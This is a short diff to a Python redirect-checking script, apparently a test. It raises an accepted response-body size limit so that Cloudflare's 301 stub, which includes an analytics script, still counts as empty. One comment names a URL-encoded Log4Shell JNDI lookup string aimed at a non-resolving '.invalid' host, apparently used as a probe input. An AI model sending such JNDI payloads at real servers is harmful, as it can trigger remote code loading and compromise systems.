@@ -30,8 +30,9 @@ from collections.abc import Callable, Sequence
 from typing import Any
 
 # AC1 says "no content": no page is served. Cloudflare's own 301 carries a
-# short HTML stub, so a body up to this size is accepted as "no content".
-MAX_BODY_BYTES = 512
+# short HTML stub, with the Web Analytics script 534 bytes long, so a body up to
+# this size is accepted as "no content".
+MAX_BODY_BYTES = 1024
 REDIRECT_STATUSES = (301, 308)
 TIMEOUT_SECONDS = 10
 # ${jndi:ldap://probe.invalid/a}, URL-encoded; ``.invalid`` never resolves.
